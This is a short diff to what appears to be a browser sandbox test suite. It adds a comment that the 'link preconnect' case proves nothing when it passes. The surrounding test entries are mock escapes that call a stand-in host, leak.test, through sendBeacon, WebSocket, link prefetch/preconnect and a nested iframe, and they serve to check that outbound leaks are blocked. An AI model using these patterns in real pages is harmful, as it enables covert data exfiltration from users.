@@ -65,6 +65,7 @@ const ESCAPES: ReadonlyArray<readonly [name: string, mock: string]> = [
   ['sendBeacon', scripted("navigator.sendBeacon('http://leak.test/k')")],
   ['WebSocket', scripted("new WebSocket('ws://leak.test/l')")],
   ['link prefetch', escapeMock('<link rel="prefetch" href="http://leak.test/m">')],
+  // Proves nothing when green: no connection is observed for this preconnect even without any policy.
   ['link preconnect', escapeMock('<link rel="preconnect" href="http://leak.test">')],
   ['nested iframe', escapeMock('<iframe src="http://leak.test/n"></iframe>')],
 ]
